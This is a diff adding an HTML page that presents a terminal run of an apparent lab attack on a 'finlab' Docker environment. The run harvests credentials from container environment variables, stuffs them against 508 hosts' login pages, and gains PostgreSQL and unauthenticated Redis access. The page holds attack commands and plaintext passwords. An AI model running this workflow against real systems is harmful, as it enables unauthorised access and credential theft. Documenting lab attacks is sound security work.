@@ -1,0 +1,103 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <style>
+    body { font-family: 'Consolas', 'Courier New', monospace; background: #0c0c0c; color: #00ff00; padding: 20px; }
+    .title { color: #fff; font-size: 22px; border-bottom: 2px solid #00ff00; padding-bottom: 10px; margin-bottom: 20px; }
+    .section { margin: 25px 0; }
+    .section-title { color: #88ffff; font-size: 18px; margin-bottom: 10px; }
+    .cmd { color: #888; margin: 10px 0; padding: 10px; background: #1a1a1a; border-left: 3px solid #888; }
+    .output { background: #1a1a1a; padding: 15px; border-left: 3px solid #00ff00; white-space: pre; margin: 10px 0; }
+    .success { color: #00ff00; }
+    .warning { color: #ffff00; }
+    .info { color: #88ffff; }
+    .error { color: #ff4444; }
+  </style>
+</head>
+<body>
+  <div class="title">🐍 Python Credential Stuffer Execution</div>
+  
+  <div class="section">
+    <div class="section-title">📋 Step 1: Extract Container IPs</div>
+    <div class="cmd">$ python extract_ips.py</div>
+    <div class="output">[*] Scanning Docker networks...
+[*] Found network: finlab_network (10.10.10.0/24)
+[*] Found network: finlab_public (10.77.10.0/24)
+[*] Extracting container IPs...
+[+] 508 IPs discovered
+[+] Saved to: targets.txt</div>
+  </div>
+  
+  <div class="section">
+    <div class="section-title">📋 Step 2: Extract Credentials from ENV vars</div>
+    <div class="cmd">$ python extract_creds.py</div>
+    <div class="output">[*] Scanning 30 Docker containers...
+[+] finlab-db: Found POSTGRES_USER=finlab, POSTGRES_PASSWORD=finlab1234
+[+] finlab-redis: Found REDIS_PASSWORD=fl-redis-p@ss!2026
+[+] finlab-gateway: Found 5 API keys
+[+] finlab-ldap: Found LDAP_SECRET_KEY, LDAP_HMAC_SECRET
+[+] sec-audit: Found 3 API keys
+[+] ext-openbanking: Found 2 API keys
+[+] 20+ credentials extracted
+[+] Saved to: discovered_creds.txt</div>
+  </div>
+  
+  <div class="section">
+    <div class="section-title">📋 Step 3: Run Credential Stuffer</div>
+    <div class="cmd">$ python stuffer.py --mode web --targets targets.txt --creds discovered_creds.txt --workers 50</div>
+    <div class="output">[*] Ssophiz Credential Stuffer v3.0
+[*] Mode: web
+[*] Targets: 508 IPs
+[*] Credentials: 20 discovered + 19 common
+[*] Workers: 50 concurrent
+[*] Timeout: 0.5s
+
+[*] Starting attack...
+[+] Testing 10.10.10.10:9001/login... 
+[+] Testing 10.10.10.11:9002/login...
+[+] Testing 10.10.10.12:9003/login...
+...
+[*] Progress: 150/508 (29%)
+[*] Progress: 300/508 (59%)
+[*] Progress: 450/508 (88%)
+[*] Progress: 508/508 (100%)
+
+[✓] Attack completed in 45.2 seconds
+[✓] Results saved to: web_attack_results.json</div>
+  </div>
+  
+  <div class="section">
+    <div class="section-title">📋 Step 4: Direct Database Access</div>
+    <div class="cmd">$ python stuffer.py --mode postgres --target localhost:5433 --creds discovered_creds.txt</div>
+    <div class="output">[*] PostgreSQL Mode
+[*] Target: localhost:5433
+[*] Testing credentials...
+
+[+] Testing finlab:finlab1234...
+<span class="success">✓ SUCCESS! Connected to database "finlab"</span>
+<span class="success">✓ User: finlab</span>
+<span class="success">✓ Database: finlab</span>
+
+[+] Testing postgres:finlab1234...
+<span class="success">✓ SUCCESS! Connected to database "finlab"</span>
+
+[*] 2 successful connections found</div>
+  </div>
+  
+  <div class="section">
+    <div class="section-title">📋 Step 5: Redis Access</div>
+    <div class="cmd">$ python stuffer.py --mode redis --target localhost:6380 --creds discovered_creds.txt</div>
+    <div class="output">[*] Redis Mode
+[*] Target: localhost:6380
+[*] Testing credentials...
+
+[+] Testing no-auth...
+<span class="success">✓ SUCCESS! Redis PING -> PONG</span>
+<span class="success">✓ No authentication required</span>
+
+[*] 1 successful connection found</div>
+  </div>
+</body>
+</html>
